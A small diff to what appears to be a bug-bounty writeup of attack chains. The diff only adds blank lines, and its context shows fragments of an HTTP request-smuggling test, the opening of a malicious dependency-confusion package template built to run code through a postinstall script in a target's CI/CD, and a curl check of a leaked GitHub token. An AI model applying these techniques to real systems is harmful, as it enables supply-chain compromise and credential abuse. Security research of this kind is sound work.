@@ -86,6 +86,7 @@ This chain appeared 4 times in the top 100 reports and enables mass account take
 - Any endpoint behind a reverse proxy or CDN
 
 **Testing method:**
+
 ```bash
 # Send smuggled request with both headers
 POST / HTTP/1.1
@@ -139,6 +140,7 @@ This chain appeared 2 times in the top 100 reports and enables RCE on target's i
 5. Target's CI/CD installs package → arbitrary code execution via postinstall script
 
 **Malicious package template:**
+
 ```json
 {
   "name": "target-internal-package-name",
@@ -171,6 +173,7 @@ Leaked credentials in code repos or build artifacts appeared 5 times in the top 
 - Stripe key (`sk_live_`) → payment processing access
 
 **Validation PoC:**
+
 ```bash
 curl -H "Authorization: token ghp_xxxxx" https://api.github.com/user
 # If 200 → valid, check repos_access, org membership
